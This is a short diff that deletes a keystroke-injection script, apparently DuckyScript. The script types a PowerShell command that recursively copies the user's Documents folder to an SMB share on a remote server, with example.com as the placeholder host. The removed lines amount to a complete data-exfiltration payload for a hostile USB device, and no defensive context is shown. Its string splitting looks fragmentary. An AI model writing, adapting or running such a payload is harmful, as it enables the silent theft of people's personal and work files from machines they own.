@@ -1,7 +1,0 @@
-DEFINE SMB_SERVER example.com
-DEFINE SMB_SHARE sharedfolder
-STRING powershell "cp -r $env:USERPROFILE\Documents\* \\
-STRING SMB_SERVER
-STRING \
-STRING SMB_SHARE
-STRING "
